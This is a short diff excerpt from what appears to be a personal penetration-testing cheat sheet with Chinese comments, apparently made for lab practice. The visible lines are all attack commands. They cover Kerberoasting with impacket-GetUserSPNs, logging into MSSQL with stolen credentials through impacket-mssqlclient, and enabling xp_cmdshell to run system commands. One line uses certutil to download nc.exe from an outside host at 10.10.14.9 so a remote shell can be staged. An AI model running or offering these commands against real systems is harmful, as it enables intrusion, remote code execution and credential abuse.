@@ -2303,6 +2303,7 @@ impacket-GetUserSPNs "$DOMAIN/$USER:$PASS" \             ##这个做法不一定
 impacket-mssqlclient "$USER:$PASS@$IP"
 impacket-mssqlclient $DOMAIN/"$USER:$PASS@$IP"                 # 不加参数      SQL Server 内部配置的登录账户
 impacket-mssqlclient $DOMAIN/"$USER:$PASS@$IP" -windows-auth   # Windows 本地账户或域账户      !!
+ 
  enable_xp_cmdshell                                            #重要   没输入一个命令都要穿插一句这个命令
  xp_cmdshell whoami
  EXEC xp_cmdshell 'certutil -urlcache -split -f http://10.10.14.9:4000/nc.exe C:\Users\sql_svc\Desktop\64.exe';   
